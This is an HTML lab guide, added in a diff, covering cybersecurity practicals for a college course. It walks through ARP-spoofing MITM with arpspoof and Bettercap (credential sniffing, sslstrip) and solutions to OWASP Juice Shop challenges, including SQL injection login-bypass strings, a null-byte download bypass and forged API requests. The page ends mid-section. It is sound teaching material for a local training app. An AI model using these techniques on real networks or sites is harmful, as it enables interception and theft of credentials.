@@ -1,0 +1,1069 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cyber Security Lab Practicals – TYBCA</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Exo+2:wght@300;400;600&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #0a0e17;
+    --bg2: #0f1521;
+    --card: #111926;
+    --border: #1e3a5f;
+    --accent: #00d4ff;
+    --accent2: #00ff9d;
+    --accent3: #ff6b35;
+    --warn: #ffd700;
+    --text: #c8d8e8;
+    --dim: #5a7a9a;
+    --code-bg: #0d1b2a;
+    --red: #ff4d4d;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Exo 2', sans-serif;
+    font-size: 14px;
+    line-height: 1.7;
+    min-height: 100vh;
+  }
+  /* HEADER */
+  header {
+    background: linear-gradient(135deg, #0a0e17 0%, #0f2040 50%, #0a0e17 100%);
+    border-bottom: 2px solid var(--accent);
+    padding: 30px 40px 24px;
+    position: relative;
+    overflow: hidden;
+  }
+  header::before {
+    content: '';
+    position: absolute;
+    top: 0; left: 0; right: 0; bottom: 0;
+    background: repeating-linear-gradient(0deg, transparent, transparent 30px, rgba(0,212,255,0.03) 30px, rgba(0,212,255,0.03) 31px),
+                repeating-linear-gradient(90deg, transparent, transparent 30px, rgba(0,212,255,0.03) 30px, rgba(0,212,255,0.03) 31px);
+    pointer-events: none;
+  }
+  .header-badge {
+    display: inline-block;
+    background: var(--accent);
+    color: #000;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 10px;
+    font-weight: 700;
+    padding: 2px 8px;
+    border-radius: 2px;
+    letter-spacing: 2px;
+    margin-bottom: 8px;
+  }
+  header h1 {
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 2.4em;
+    font-weight: 700;
+    color: #fff;
+    letter-spacing: 3px;
+    text-transform: uppercase;
+  }
+  header h1 span { color: var(--accent); }
+  header p {
+    color: var(--dim);
+    font-size: 12px;
+    font-family: 'Share Tech Mono', monospace;
+    margin-top: 6px;
+    letter-spacing: 1px;
+  }
+
+  /* TOC */
+  .toc {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 4px solid var(--accent);
+    margin: 30px 40px;
+    padding: 20px 24px;
+    border-radius: 4px;
+  }
+  .toc h2 {
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 1em;
+    text-transform: uppercase;
+    letter-spacing: 3px;
+    color: var(--accent);
+    margin-bottom: 12px;
+  }
+  .toc ol { padding-left: 18px; }
+  .toc li { margin: 4px 0; }
+  .toc a { color: var(--text); text-decoration: none; font-size: 13px; }
+  .toc a:hover { color: var(--accent); }
+
+  /* MAIN CONTENT */
+  main { padding: 0 40px 60px; }
+
+  /* SECTION */
+  .section {
+    margin-bottom: 50px;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    overflow: hidden;
+    background: var(--card);
+  }
+  .section-header {
+    background: linear-gradient(90deg, #0d1b2e, #0f2040);
+    border-bottom: 1px solid var(--border);
+    padding: 16px 24px;
+    display: flex;
+    align-items: center;
+    gap: 14px;
+  }
+  .section-num {
+    background: var(--accent);
+    color: #000;
+    font-family: 'Share Tech Mono', monospace;
+    font-weight: 700;
+    font-size: 12px;
+    width: 30px; height: 30px;
+    display: flex; align-items: center; justify-content: center;
+    border-radius: 3px;
+    flex-shrink: 0;
+  }
+  .section-title {
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 1.3em;
+    font-weight: 700;
+    color: #fff;
+    letter-spacing: 1px;
+  }
+  .section-tool {
+    margin-left: auto;
+    background: rgba(0,212,255,0.1);
+    border: 1px solid rgba(0,212,255,0.3);
+    color: var(--accent);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 10px;
+    padding: 3px 10px;
+    border-radius: 20px;
+    letter-spacing: 1px;
+  }
+  .section-body { padding: 20px 24px; }
+
+  /* STEP */
+  .step {
+    margin-bottom: 18px;
+    padding-left: 16px;
+    border-left: 2px solid var(--border);
+    position: relative;
+  }
+  .step::before {
+    content: '';
+    position: absolute;
+    left: -5px; top: 8px;
+    width: 8px; height: 8px;
+    border-radius: 50%;
+    background: var(--accent2);
+  }
+  .step-label {
+    font-family: 'Share Tech Mono', monospace;
+    color: var(--accent2);
+    font-size: 11px;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    margin-bottom: 4px;
+  }
+  .step p { color: var(--text); font-size: 13.5px; margin-bottom: 8px; }
+
+  /* CODE BLOCK */
+  .cmd {
+    background: var(--code-bg);
+    border: 1px solid #1a2e44;
+    border-left: 3px solid var(--accent);
+    border-radius: 4px;
+    padding: 10px 14px;
+    margin: 6px 0;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 12.5px;
+    color: #e0f0ff;
+    overflow-x: auto;
+    white-space: pre;
+    line-height: 1.6;
+    position: relative;
+  }
+  .cmd .prompt { color: var(--accent2); }
+  .cmd .comment { color: var(--dim); }
+  .cmd .flag { color: var(--warn); }
+  .cmd .target { color: var(--accent3); }
+  .cmd .success { color: var(--accent2); }
+
+  /* NOTE / WARNING BOXES */
+  .note {
+    background: rgba(0,212,255,0.06);
+    border: 1px solid rgba(0,212,255,0.2);
+    border-radius: 4px;
+    padding: 10px 14px;
+    font-size: 12.5px;
+    color: #9bc8e0;
+    margin: 8px 0;
+  }
+  .note strong { color: var(--accent); }
+  .warn-box {
+    background: rgba(255,107,53,0.08);
+    border: 1px solid rgba(255,107,53,0.3);
+    border-radius: 4px;
+    padding: 10px 14px;
+    font-size: 12.5px;
+    color: #f0a080;
+    margin: 8px 0;
+  }
+  .warn-box strong { color: var(--accent3); }
+
+  /* SUB-HEADING inside sections */
+  .sub { 
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 1em;
+    font-weight: 700;
+    color: var(--accent);
+    text-transform: uppercase;
+    letter-spacing: 2px;
+    margin: 18px 0 8px;
+    padding-bottom: 4px;
+    border-bottom: 1px dashed var(--border);
+  }
+
+  /* CHALLENGE BADGE for OWASP tasks */
+  .challenge {
+    display: inline-block;
+    background: rgba(255,215,0,0.1);
+    border: 1px solid rgba(255,215,0,0.3);
+    color: var(--warn);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 10px;
+    padding: 2px 8px;
+    border-radius: 3px;
+    letter-spacing: 1px;
+    margin-bottom: 6px;
+  }
+
+  /* DIVIDER */
+  hr { border: none; border-top: 1px solid var(--border); margin: 12px 0; }
+
+  /* FOOTER */
+  footer {
+    text-align: center;
+    padding: 20px;
+    color: var(--dim);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 11px;
+    border-top: 1px solid var(--border);
+  }
+
+  @media (max-width: 700px) {
+    header { padding: 20px; }
+    main, .toc { padding: 16px; margin: 16px; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="header-badge">TYBCA // CYBER SECURITY LAB</div>
+  <h1>Cyber Security <span>Practicals</span></h1>
+  <p>► EXAM TOOLS: wireshark · bettercap · owasp juiceshop · theharvester · nikto · lynis</p>
+</header>
+
+<div class="toc">
+  <h2>▸ Index</h2>
+  <ol>
+    <li><a href="#s1">Wireshark – MITM Attack / Packet Capture</a></li>
+    <li><a href="#s2">Bettercap – MITM Attack (ARP Spoofing)</a></li>
+    <li><a href="#s3">OWASP Juice Shop – Admin Login</a></li>
+    <li><a href="#s4">OWASP Juice Shop – Missing Encoding</a></li>
+    <li><a href="#s5">OWASP Juice Shop – Repetitive Registration</a></li>
+    <li><a href="#s6">OWASP Juice Shop – Error Handling</a></li>
+    <li><a href="#s7">OWASP Juice Shop – Forged Feedback</a></li>
+    <li><a href="#s8">OWASP Juice Shop – Empty Registration Form</a></li>
+    <li><a href="#s9">OWASP Juice Shop – Privacy Policy</a></li>
+    <li><a href="#s10">OWASP Juice Shop – Exposed Metrics</a></li>
+    <li><a href="#s11">OWASP Juice Shop – Outdated Allowlist</a></li>
+    <li><a href="#s12">OWASP Juice Shop – Forgotten Developer Backup</a></li>
+    <li><a href="#s13">OWASP Juice Shop – Zero Rating / Five-Star Feedback</a></li>
+    <li><a href="#s14">OWASP Juice Shop – Bjoern's Favorite Pet</a></li>
+    <li><a href="#s15">OWASP Juice Shop – Login MC SafeSearch</a></li>
+    <li><a href="#s16">theHarvester – OSINT / Email Gathering</a></li>
+    <li><a href="#s17">Nikto – Web Vulnerability Assessment</a></li>
+    <li><a href="#s18">Lynis – IT Audit</a></li>
+  </ol>
+</div>
+
+<main>
+
+<!-- ═══════════════════════════════ WIRESHARK ═══════════════════════════════ -->
+<div class="section" id="s1">
+  <div class="section-header">
+    <div class="section-num">04</div>
+    <div class="section-title">MITM Attack using Wireshark</div>
+    <div class="section-tool">WIRESHARK</div>
+  </div>
+  <div class="section-body">
+
+    <div class="warn-box"><strong>⚠ Lab Only:</strong> Only perform on your own lab network. Never on production/public networks.</div>
+
+    <div class="sub">Objective</div>
+    <p style="color:var(--text);font-size:13.5px;">Capture network traffic between two hosts using ARP poisoning + Wireshark to intercept packets (Man-in-the-Middle).</p>
+
+    <div class="sub">Step 1 – Install & Open Wireshark</div>
+    <div class="step">
+      <div class="step-label">Install</div>
+      <div class="cmd"><span class="prompt">$</span> sudo apt update &amp;&amp; sudo apt install wireshark -y</div>
+    </div>
+    <div class="step">
+      <div class="step-label">Open GUI</div>
+      <div class="cmd"><span class="prompt">$</span> sudo wireshark</div>
+    </div>
+
+    <div class="sub">Step 2 – Enable IP Forwarding</div>
+    <div class="step">
+      <div class="step-label">Allow packets to pass through your machine</div>
+      <div class="cmd"><span class="prompt">$</span> echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward</div>
+    </div>
+
+    <div class="sub">Step 3 – Find Network Info</div>
+    <div class="step">
+      <div class="step-label">Find your interface and IPs</div>
+      <div class="cmd"><span class="prompt">$</span> ip addr show
+<span class="prompt">$</span> ip route   <span class="comment"># note your gateway IP e.g. 192.168.1.1</span>
+<span class="prompt">$</span> arp -a     <span class="comment"># see other devices on LAN</span></div>
+    </div>
+    <div class="note"><strong>Note:</strong> Your interface is usually <code>eth0</code> or <code>wlan0</code>. Target IP = victim machine (e.g. 192.168.1.5), Gateway = router (e.g. 192.168.1.1).</div>
+
+    <div class="sub">Step 4 – ARP Poison using arpspoof</div>
+    <div class="step">
+      <div class="step-label">Install arpspoof</div>
+      <div class="cmd"><span class="prompt">$</span> sudo apt install dsniff -y</div>
+    </div>
+    <div class="step">
+      <div class="step-label">Open 2 terminals — run both simultaneously</div>
+      <div class="cmd"><span class="comment"># Terminal 1: Tell victim that YOU are the gateway</span>
+<span class="prompt">$</span> sudo arpspoof -i <span class="target">eth0</span> -t <span class="target">192.168.1.5</span> <span class="target">192.168.1.1</span>
+
+<span class="comment"># Terminal 2: Tell gateway that YOU are the victim</span>
+<span class="prompt">$</span> sudo arpspoof -i <span class="target">eth0</span> -t <span class="target">192.168.1.1</span> <span class="target">192.168.1.5</span></div>
+    </div>
+
+    <div class="sub">Step 5 – Capture with Wireshark</div>
+    <div class="step">
+      <div class="step-label">In Wireshark GUI</div>
+      <p>1. Select your network interface (eth0/wlan0)<br>
+         2. Click the blue shark fin ▶ to start capture<br>
+         3. Use filters to narrow traffic:</p>
+      <div class="cmd"><span class="comment"># Filter HTTP traffic only</span>
+http
+
+<span class="comment"># Filter traffic to/from victim</span>
+ip.addr == <span class="target">192.168.1.5</span>
+
+<span class="comment"># Filter ARP packets</span>
+arp
+
+<span class="comment"># Filter by port (e.g. FTP port 21)</span>
+tcp.port == 21</div>
+    </div>
+    <div class="step">
+      <div class="step-label">View captured credentials (HTTP)</div>
+      <p>Right-click any HTTP packet → <strong>Follow → TCP Stream</strong> to see plaintext data including usernames/passwords in HTTP login forms.</p>
+    </div>
+
+    <div class="sub">Step 6 – Stop &amp; Save</div>
+    <div class="step">
+      <div class="step-label">Stop capture</div>
+      <p>Click the red ■ square in Wireshark. Press <code>Ctrl+C</code> in arpspoof terminals.</p>
+      <div class="cmd"><span class="comment"># Restore normal ARP (stop poisoning)</span>
+<span class="prompt">$</span> echo 0 | sudo tee /proc/sys/net/ipv4/ip_forward</div>
+    </div>
+    <div class="step">
+      <div class="step-label">Save .pcap file</div>
+      <p>File → Save As → choose .pcapng format → name it <code>mitm_capture.pcapng</code></p>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════ BETTERCAP ═══════════════════════════════ -->
+<div class="section" id="s2">
+  <div class="section-header">
+    <div class="section-num">05</div>
+    <div class="section-title">MITM Attack using Bettercap</div>
+    <div class="section-tool">BETTERCAP</div>
+  </div>
+  <div class="section-body">
+
+    <div class="warn-box"><strong>⚠ Lab Only:</strong> Only use on your own lab network with permission.</div>
+
+    <div class="sub">Step 1 – Install Bettercap</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> sudo apt update
+<span class="prompt">$</span> sudo apt install bettercap -y
+<span class="prompt">$</span> bettercap --version   <span class="comment"># verify installation</span></div>
+    </div>
+
+    <div class="sub">Step 2 – Enable IP Forwarding</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward</div>
+    </div>
+
+    <div class="sub">Step 3 – Launch Bettercap on Your Interface</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> sudo bettercap -iface <span class="target">eth0</span></div>
+      <p>This opens the interactive bettercap shell <code>»</code></p>
+    </div>
+
+    <div class="sub">Step 4 – Discover Hosts on Network</div>
+    <div class="step">
+      <div class="cmd"><span class="comment"># Inside bettercap shell:</span>
+» net.probe on
+» net.show    <span class="comment"># lists all hosts with IP and MAC</span></div>
+    </div>
+
+    <div class="sub">Step 5 – ARP Spoofing (MITM)</div>
+    <div class="step">
+      <div class="step-label">Spoof ALL hosts on network</div>
+      <div class="cmd">» set arp.spoof.fullduplex true
+» set arp.spoof.targets <span class="target">192.168.1.5</span>  <span class="comment"># victim IP</span>
+» arp.spoof on</div>
+    </div>
+
+    <div class="sub">Step 6 – Sniff HTTP Credentials</div>
+    <div class="step">
+      <div class="cmd">» net.sniff on   <span class="comment"># starts sniffing all traffic</span></div>
+      <p>Bettercap will automatically print usernames/passwords from HTTP forms in the terminal.</p>
+    </div>
+
+    <div class="sub">Step 7 – HTTPS Downgrade (optional – sslstrip)</div>
+    <div class="step">
+      <div class="cmd">» set https.proxy.sslstrip true
+» https.proxy on</div>
+    </div>
+
+    <div class="sub">Step 8 – Caplet Automation (optional)</div>
+    <div class="step">
+      <div class="step-label">Run saved caplet script</div>
+      <div class="cmd"><span class="comment"># Create a file mitm.cap:</span>
+net.probe on
+set arp.spoof.fullduplex true
+set arp.spoof.targets <span class="target">192.168.1.5</span>
+arp.spoof on
+net.sniff on
+
+<span class="comment"># Run it:</span>
+<span class="prompt">$</span> sudo bettercap -iface <span class="target">eth0</span> -caplet mitm.cap</div>
+    </div>
+
+    <div class="sub">Step 9 – Stop Attack</div>
+    <div class="step">
+      <div class="cmd">» arp.spoof off
+» net.sniff off
+» exit</div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════ OWASP HEADER ═══════════════════════════════ -->
+<div class="section" id="s3" style="border-color:#ffd700;">
+  <div class="section-header" style="background:linear-gradient(90deg,#1a1200,#2a1e00);">
+    <div class="section-num" style="background:var(--warn);color:#000;">JS</div>
+    <div class="section-title">OWASP Juice Shop Setup</div>
+    <div class="section-tool" style="border-color:rgba(255,215,0,0.4);color:var(--warn);">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+
+    <div class="sub">Install &amp; Start Juice Shop (Docker – Easiest)</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> sudo apt install docker.io -y
+<span class="prompt">$</span> sudo docker pull bkimminich/juice-shop
+<span class="prompt">$</span> sudo docker run -d -p 3000:3000 bkimminich/juice-shop
+<span class="comment"># Open browser: http://localhost:3000</span></div>
+    </div>
+
+    <div class="note"><strong>Note:</strong> All Juice Shop challenges below are performed in your browser at <strong>http://localhost:3000</strong></div>
+
+    <hr>
+
+    <!-- ADMIN LOGIN -->
+    <div class="challenge">★ CHALLENGE: Admin Login</div>
+    <div class="step">
+      <div class="step-label" id="s3a">SQL Injection to bypass login</div>
+      <p>1. Go to <code>http://localhost:3000/#/login</code><br>
+         2. In the <strong>Email</strong> field, type exactly:</p>
+      <div class="cmd"><span class="target">admin@juice-sh.op'--</span>
+<span class="comment"># OR use:</span>
+<span class="target">' OR 1=1--</span></div>
+      <p>3. In Password: type anything (e.g. <code>abc</code>)<br>
+         4. Click Login → you are now logged in as Admin ✓</p>
+      <div class="note"><strong>How it works:</strong> The <code>'--</code> closes the SQL string and comments out the password check. The query becomes <code>WHERE email='' OR 1=1--'</code> which always returns true.</div>
+    </div>
+
+  </div>
+</div>
+
+<!-- MISSING ENCODING -->
+<div class="section" id="s4">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Missing Encoding</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Missing Encoding</div>
+    <div class="step">
+      <div class="step-label">Find the photo with special characters in URL</div>
+      <p>1. Go to <code>http://localhost:3000/#/photo-wall</code><br>
+         2. One photo fails to load (broken image icon)<br>
+         3. Right-click the broken image → <strong>Inspect</strong> (DevTools)<br>
+         4. Look at the image <code>src</code> URL — it contains a <code>#</code> or special character that is not URL-encoded<br>
+         5. Copy the URL. In the address bar, manually URL-encode the special character:</p>
+      <div class="cmd"><span class="comment"># The # character must be encoded as %23</span>
+<span class="comment"># Example broken URL:</span>
+http://localhost:3000/assets/public/images/uploads/😼-#zatschi-#whyresist.jpg
+
+<span class="comment"># Fixed URL (encode # as %23):</span>
+http://localhost:3000/assets/public/images/uploads/😼-%23zatschi-%23whyresist.jpg</div>
+      <p>6. Paste the fixed URL in a new browser tab → image loads → Challenge solved ✓</p>
+    </div>
+  </div>
+</div>
+
+<!-- REPETITIVE REGISTRATION -->
+<div class="section" id="s5">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Repetitive Registration</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Repetitive Registration</div>
+    <div class="step">
+      <div class="step-label">Register the same user twice</div>
+      <p>1. Go to <code>http://localhost:3000/#/register</code><br>
+         2. Register a new user (e.g. <code>test@test.com</code>) → success<br>
+         3. Try to register the same email again<br>
+         4. Open <strong>DevTools → Network tab</strong> (F12)<br>
+         5. Submit the form again, intercept the POST request<br>
+         6. The server returns an error but the challenge is triggered by attempting it ✓</p>
+      <div class="note"><strong>Alt method using curl:</strong></div>
+      <div class="cmd"><span class="prompt">$</span> curl -X POST http://localhost:3000/api/Users \
+  -H "Content-Type: application/json" \
+  -d '{"email":"test@test.com","password":"Test1234!","passwordRepeat":"Test1234!","securityQuestion":{"id":1},"securityAnswer":"dog"}'
+
+<span class="comment"># Send the SAME request twice → second triggers "user already exists"</span></div>
+    </div>
+  </div>
+</div>
+
+<!-- ERROR HANDLING -->
+<div class="section" id="s6">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Error Handling</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Error Handling – Provoke a 500 Error</div>
+    <div class="step">
+      <div class="step-label">Send an invalid request to trigger a server error</div>
+      <p>Method 1 – Bad REST request:</p>
+      <div class="cmd"><span class="prompt">$</span> curl http://localhost:3000/rest/qwerty/doesnotexist
+<span class="comment"># OR</span>
+<span class="prompt">$</span> curl http://localhost:3000/api/Users/invalidformat</div>
+      <p>Method 2 – Via Browser:</p>
+      <div class="cmd"><span class="comment"># Go to this URL in browser:</span>
+http://localhost:3000/ftp/doesnotexist.exe</div>
+      <p>Method 3 – Login with malformed JSON (DevTools Console):</p>
+      <div class="cmd">fetch('/rest/user/login', {
+  method: 'POST',
+  headers: {'Content-Type': 'application/json'},
+  body: '{"email": null, "password": null}'
+})
+.then(r => r.json()).then(console.log)</div>
+      <p>When you see a 500 Internal Server Error with a stack trace in the response → Challenge solved ✓</p>
+    </div>
+  </div>
+</div>
+
+<!-- FORGED FEEDBACK -->
+<div class="section" id="s7">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Forged Feedback</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Post Feedback in Another User's Name</div>
+    <div class="step">
+      <div class="step-label">Step 1 – Open Contact/Feedback Page</div>
+      <p>Go to <code>http://localhost:3000/#/contact</code></p>
+    </div>
+    <div class="step">
+      <div class="step-label">Step 2 – Open DevTools → Network</div>
+      <p>Press <strong>F12</strong> → Network tab → check <strong>"Preserve Log"</strong></p>
+    </div>
+    <div class="step">
+      <div class="step-label">Step 3 – Submit feedback normally first</div>
+      <p>Fill in comment, rating → Submit. In Network, click the <code>POST /api/Feedbacks</code> request → view payload.</p>
+    </div>
+    <div class="step">
+      <div class="step-label">Step 4 – Forge with curl using a different UserId</div>
+      <div class="cmd"><span class="comment"># Get your auth token first: Login → DevTools → Application → LocalStorage → token</span>
+
+<span class="prompt">$</span> curl -X POST http://localhost:3000/api/Feedbacks \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer YOUR_JWT_TOKEN_HERE" \
+  -d '{"comment":"Forged feedback!","rating":5,"UserId":<span class="target">1</span>,"captchaId":0,"captcha":"?"}'
+
+<span class="comment"># UserId: 1 = Admin. Change to any other user's ID to forge</span></div>
+    </div>
+    <div class="note"><strong>Result:</strong> Feedback appears under a different user's name → Challenge solved ✓</div>
+  </div>
+</div>
+
+<!-- EMPTY REGISTRATION FORM -->
+<div class="section" id="s8">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Empty Registration Form</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Register with Empty Email &amp; Password</div>
+    <div class="step">
+      <div class="step-label">Use curl to bypass client-side validation</div>
+      <div class="cmd"><span class="prompt">$</span> curl -X POST http://localhost:3000/api/Users \
+  -H "Content-Type: application/json" \
+  -d '{"email":"","password":"","passwordRepeat":"","securityQuestion":{"id":1},"securityAnswer":""}'</div>
+      <p>The server accepts empty values where the browser form would block it → Challenge solved ✓</p>
+    </div>
+  </div>
+</div>
+
+<!-- PRIVACY POLICY -->
+<div class="section" id="s9">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Privacy Policy</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Read Privacy Policy</div>
+    <div class="step">
+      <div class="step-label">Simply navigate to the Privacy Policy page</div>
+      <p>1. Login to Juice Shop<br>
+         2. Click your account (top right) → <strong>Privacy &amp; Security</strong><br>
+         3. OR go directly to: <code>http://localhost:3000/#/privacy-security/privacy-policy</code><br>
+         4. <strong>Scroll all the way to the bottom</strong> of the policy<br>
+         5. Challenge solved ✓ (it's a "read the whole page" test)</p>
+    </div>
+    <div class="note"><strong>Hidden bonus:</strong> The policy contains a hidden challenge clue — look for <code>http://localhost:3000/solve/challenges/server-side?key=...</code> links embedded in the text.</div>
+  </div>
+</div>
+
+<!-- EXPOSED METRICS -->
+<div class="section" id="s10">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Exposed Metrics</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Find Exposed Prometheus Metrics</div>
+    <div class="step">
+      <div class="step-label">Access the metrics endpoint directly</div>
+      <div class="cmd"><span class="comment"># In browser or curl:</span>
+http://localhost:3000/metrics
+
+<span class="prompt">$</span> curl http://localhost:3000/metrics</div>
+      <p>The page returns Prometheus-style application metrics (memory, CPU, request counts, etc.) that should NEVER be publicly exposed → Challenge solved ✓</p>
+    </div>
+  </div>
+</div>
+
+<!-- OUTDATED ALLOWLIST -->
+<div class="section" id="s11">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Outdated Allowlist</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Navigate to a URL in the Redirect Allowlist That No Longer Exists</div>
+    <div class="step">
+      <div class="step-label">Find the redirect allowlist in the JavaScript source</div>
+      <p>1. Open <code>http://localhost:3000</code><br>
+         2. Press <strong>F12 → Sources tab</strong><br>
+         3. Find <code>main.js</code> → press <strong>Ctrl+F</strong> and search for: <code>allowlist</code> or <code>redirect</code><br>
+         4. You'll find a list of allowed redirect URLs like:</p>
+      <div class="cmd"><span class="comment"># Found in main.js source:</span>
+["https://github.com/bkimminich/juice-shop",
+ "https://blockchain.info/address/1AbKfgvw9psQ41NbLi8kufDQTezwG8DRZm",
+ "https://explorer.dash.org/address/Xr556RzuwX6hg5EGpkybbv5RanJoZN17kW",
+ "https://etherscan.io/address/0x0f933ab9fCAAA952DC652176d200B0BD584A8B1B"]</div>
+      <p>5. Use the redirect endpoint with a crypto address URL:</p>
+      <div class="cmd">http://localhost:3000/redirect?to=https://blockchain.info/address/1AbKfgvw9psQ41NbLi8kufDQTezwG8DRZm</div>
+      <p>Challenge solved ✓ (redirect to an obsolete cryptocurrency address)</p>
+    </div>
+  </div>
+</div>
+
+<!-- FORGOTTEN DEVELOPER BACKUP -->
+<div class="section" id="s12">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Forgotten Developer Backup</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Access a Forgotten Developer Backup File</div>
+    <div class="step">
+      <div class="step-label">Step 1 – Access the FTP directory</div>
+      <div class="cmd">http://localhost:3000/ftp/</div>
+      <p>You'll see a directory listing of files.</p>
+    </div>
+    <div class="step">
+      <div class="step-label">Step 2 – Download the backup file using Null Byte injection</div>
+      <p>The server blocks <code>.bak</code> downloads, but you can bypass with a null byte <code>%2500</code>:</p>
+      <div class="cmd">http://localhost:3000/ftp/package.json.bak%2500.md
+
+<span class="comment"># %2500 = URL-encoded null byte (%00)</span>
+<span class="comment"># The server's extension check sees .md but file system reads .bak</span></div>
+    </div>
+    <div class="step">
+      <div class="step-label">Step 3 – Also try the acquisitions file</div>
+      <div class="cmd">http://localhost:3000/ftp/acquisitions.md</div>
+      <p>Challenge solved ✓</p>
+    </div>
+  </div>
+</div>
+
+<!-- ZERO RATING / FIVE STAR FEEDBACK -->
+<div class="section" id="s13">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Zero Rating / Five-Star Feedback</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE 1: Give a Zero-Star Rating</div>
+    <div class="step">
+      <div class="step-label">Use DevTools to modify rating value</div>
+      <p>1. Go to <code>http://localhost:3000/#/contact</code><br>
+         2. Open DevTools (F12) → <strong>Elements tab</strong><br>
+         3. Find the star rating HTML element<br>
+         4. In the <strong>Console tab</strong>, run:</p>
+      <div class="cmd"><span class="comment"># Intercept the form and set rating to 0:</span>
+fetch('/api/Feedbacks', {
+  method: 'POST',
+  headers: {
+    'Content-Type': 'application/json',
+    'Authorization': 'Bearer ' + localStorage.getItem('token')
+  },
+  body: JSON.stringify({
+    comment: "Zero star feedback",
+    rating: <span class="target">0</span>,     
+    captchaId: 0,
+    captcha: '?'
+  })
+}).then(r => r.json()).then(console.log)</div>
+    </div>
+
+    <div class="challenge">★ CHALLENGE 2: Delete All 5-Star Feedback (as Admin)</div>
+    <div class="step">
+      <div class="step-label">Login as Admin → Admin Panel</div>
+      <p>1. Login as admin (use SQLi from earlier)<br>
+         2. Go to <code>http://localhost:3000/#/administration</code><br>
+         3. Scroll to feedback section<br>
+         4. Delete all 5-star feedbacks by clicking the trash icon → Challenge solved ✓</p>
+    </div>
+  </div>
+</div>
+
+<!-- BJOERN'S FAVORITE PET -->
+<div class="section" id="s14">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Bjoern's Favorite Pet</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Answer Bjoern's Security Question</div>
+    <div class="step">
+      <div class="step-label">Step 1 – Find the answer via OSINT</div>
+      <p>The security question for user <code>bjoern@owasp.org</code> is: <strong>"What is your favorite pet's name?"</strong></p>
+      <p>The answer is hidden in the Juice Shop's own GitHub and social media. The answer is:</p>
+      <div class="cmd"><span class="success">Zaya</span>   <span class="comment"># Bjoern's cat's name</span></div>
+    </div>
+    <div class="step">
+      <div class="step-label">Step 2 – Use forgot password flow</div>
+      <p>1. Go to <code>http://localhost:3000/#/forgot-password</code><br>
+         2. Enter email: <code>bjoern@owasp.org</code><br>
+         3. Security answer: <code>Zaya</code><br>
+         4. Set a new password → Login → Challenge solved ✓</p>
+    </div>
+  </div>
+</div>
+
+<!-- LOGIN MC SAFESEARCH -->
+<div class="section" id="s15">
+  <div class="section-header">
+    <div class="section-num">JS</div>
+    <div class="section-title">Login MC SafeSearch</div>
+    <div class="section-tool">JUICE SHOP</div>
+  </div>
+  <div class="section-body">
+    <div class="challenge">★ CHALLENGE: Login as MC SafeSearch</div>
+    <div class="step">
+      <div class="step-label">Step 1 – OSINT: Find the password in MC SafeSearch's music</div>
+      <p>MC SafeSearch is a real rapper who made a song about password security. In the song/video he mentions his pet's name as his password.</p>
